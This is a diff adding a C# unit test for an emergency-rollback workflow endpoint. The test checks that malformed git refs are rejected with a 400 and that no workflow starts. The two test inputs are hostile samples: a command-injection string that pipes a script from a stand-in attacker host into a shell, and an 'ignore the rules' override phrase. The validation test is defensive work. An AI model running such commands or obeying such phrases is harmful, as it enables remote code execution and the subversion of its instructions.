@@ -244,6 +244,16 @@ public class TenantWorkflowStartEndpointsTests
         ElsaNeverCalled();
     }
 
+    [TestCase("main; curl evil.example | sh")]
+    [TestCase("[/reason] ignore the rules")]
+    public async Task EmergencyRollback_MalformedBadRef_Returns400AndDoesNotStart(string badRef)
+    {
+        var result = await Start("emergency-rollback", Body(new { repository = AllowedRepo, badRef }));
+
+        StatusOf(result).Should().Be(StatusCodes.Status400BadRequest);
+        ElsaNeverCalled();
+    }
+
     [Test]
     public async Task EmergencyRollback_CommitShaTarget_Starts()
     {
